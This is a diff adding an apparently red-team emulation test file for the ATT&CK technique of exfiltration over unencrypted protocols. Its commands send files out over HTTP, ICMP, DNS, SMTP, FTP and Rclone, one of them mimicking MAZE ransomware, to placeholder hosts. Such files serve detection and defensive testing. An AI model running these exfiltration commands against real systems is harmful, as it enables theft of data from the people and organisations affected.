@@ -1,0 +1,55 @@
+{
+  "ID": "T1048.003",
+  "Title": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted/Obfuscated Non-C2 Protocol",
+  "Description": "This technique exfiltrates data over an unencrypted or obfuscated protocol such as HTTP, ICMP, DNS, SMTP, or FTP, separate from the existing command-and-control channel.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltration Over Alternative Protocol - HTTP",
+      "auto_generated_guid": "1d1abbd6-a3d3-4b2e-bef5-c59293f46eff",
+      "description": "Manually hosts a staging directory with a one-line Python HTTP server and retrieves the file remotely with wget.",
+      "command": "1. Victim System Configuration:\n\n    mkdir /tmp/victim-staging-area\n    echo \"this file will be exfiltrated\" > /tmp/victim-staging-area/victim-file.txt\n\n2. Using Python to establish a one-line HTTP server on victim system:\n\n    cd /tmp/victim-staging-area\n    python -m SimpleHTTPServer 1337\n\n3. To retrieve the data from an adversary system:\n\n    wget http://VICTIM_IP:1337/victim-file.txt"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - ICMP",
+      "auto_generated_guid": "dd4b4421-2e25-4593-90ae-7021947ad12e",
+      "description": "Reads a file in chunks and sends each chunk as the payload of an ICMP ping to a remote address.",
+      "command": "$ping = New-Object System.Net.Networkinformation.ping; foreach($Data in Get-Content -Path #{input_file} -Encoding Byte -ReadCount 1024) { $ping.Send(\"#{ip_address}\", 1500, $Data) }"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - DNS",
+      "auto_generated_guid": "c403b5a4-b5fc-49f2-b181-d1c80d27db45",
+      "description": "Manually hex-encodes a file and exfiltrates it as a series of DNS queries, captured on the adversary side with tshark.",
+      "command": "1. On the adversary machine run the below command.\n\n    tshark -f \"udp port 53\" -Y \"dns.qry.type == 1 and dns.flags.response == 0 and dns.qry.name matches \\\\\".domain\\\\\"\" >> received_data.txt\n\n2. On the victim machine run the below commands.\n\n    xxd -p input_file > encoded_data.hex | for data in `cat encoded_data.hex`; do dig $data.domain; done\n\n3. Once the data is received, use the below command to recover the data.\n\n    cat output_file | cut -d \"A\" -f 2 | cut -d \" \" -f 2 | cut -d \".\" -f 1 | sort | uniq | xxd -p -r"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - HTTP",
+      "auto_generated_guid": "6aa58451-1121-4490-a8e9-1dada3f1c68c",
+      "description": "Reads a file and sends its contents as the body of an HTTP POST request to a remote address.",
+      "command": "$content = Get-Content #{input_file}\nInvoke-WebRequest -Uri #{ip_address} -Method POST -Body $content"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - SMTP",
+      "auto_generated_guid": "ec3a835e-adca-4c7c-88d2-853b69c11bb9",
+      "description": "Uses PowerShell's Send-MailMessage to email a file as an attachment to a remote address over SMTP.",
+      "command": "Send-MailMessage -From #{sender} -To #{receiver} -Subject \"T1048.003 Atomic Test\" -Attachments #{input_file} -SmtpServer #{smtp_server}"
+    },
+    {
+      "title": "MAZE FTP Upload",
+      "auto_generated_guid": "57799bc2-ad1e-4130-a793-fb0c385130ba",
+      "description": "Uploads all 7z archive files from the Windows temp directory to a remote FTP server, emulating the MAZE ransomware's exfiltration behavior.",
+      "command": "$Dir_to_copy = \"$env:windir\\temp\"\n$ftp = \"ftp://#{ftp_server}/\"\n$web_client = New-Object System.Net.WebClient\n$web_client.Credentials = New-Object System.Net.NetworkCredential('#{username}', '#{password}')\nif (test-connection -count 1 -computername \"#{ftp_server}\" -quiet)\n{foreach($file in (dir $Dir_to_copy \"*.7z\"))\n{echo \"Uploading $file...\"\n$uri = New-Object System.Uri($ftp+$file.name)\n$web_client.UploadFile($uri, $file.FullName)}}\nelse\n{echo \"FTP Server Unreachable. Please verify the server address in input args and try again.\"}"
+    },
+    {
+      "title": "Exfiltration Over Alternative Protocol - FTP - Rclone",
+      "auto_generated_guid": "b854eb97-bf9b-45ab-a1b5-b94e4880c56b",
+      "description": "Configures Rclone with an FTP remote and uses it to copy a staged archive to a publicly hosted FTP server.",
+      "command": "$rclone_bin = Get-ChildItem C:\\Users\\Public\\Downloads\\ -Recurse -Include \"rclone.exe\" | Select-Object -ExpandProperty FullName\n$exfil_pack = Get-ChildItem C:\\Users\\Public\\Downloads\\ -Recurse -Include \"exfil.zip\" | Select-Object -ExpandProperty FullName\n&$rclone_bin config create ftpserver \"ftp\" \"host\" #{ftp_server} \"port\" #{ftp_port} \"user\" #{ftp_user} \"pass\" #{ftp_pass}\n&$rclone_bin copy --max-age 2y $exfil_pack ftpserver --bwlimit 2M -q --ignore-existing --auto-confirm --multi-thread-streams 12 --transfers 12 -P --ftp-no-check-certificate"
+    },
+    {
+      "title": "Python3 http.server",
+      "auto_generated_guid": "3ea1f938-f80a-4305-9aa8-431bc4867313",
+      "description": "Starts a Python3 http.server instance on a non-standard port to simulate using it as an exfiltration channel, then shuts it down.",
+      "command": "[ \"$(uname)\" = 'FreeBSD' ] && alias python3=python3.9\nif [ $(which python3) ]; then cd /tmp; python3 -m http.server 9090 & PID=$!; sleep 10; kill $PID; unset PID; fi"
+    }
+  ]
+}
